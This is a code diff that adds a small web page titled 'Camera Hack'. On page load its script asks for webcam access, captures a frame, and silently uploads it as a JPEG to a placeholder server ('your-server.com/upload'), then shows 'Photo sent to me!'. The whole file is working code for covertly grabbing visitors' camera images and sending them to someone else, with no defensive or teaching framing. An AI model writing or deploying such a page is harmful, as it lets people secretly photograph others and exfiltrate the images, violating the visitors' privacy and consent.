@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Camera Hack</title>
+</head>
+<body>
+    <h1>Let’s take your photo!</h1>
+    <script>
+        async function takePhoto() {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            const dataURL = canvas.toDataURL('image/jpeg');
+            const img = dataURL.replace(/^data:image\/(png|jpeg);base64/, 'data:image/jpeg;base64');
+
+            const formData = new FormData();
+            formData.append('photo', img);
+
+            const response = await fetch('https://your-server.com/upload', {
+                method: 'POST',
+                body: formData
+            });
+
+            alert('Photo sent to me!'); // 📸
+        }
+
+        takePhoto();
+    </script>
+</body>
+</html>
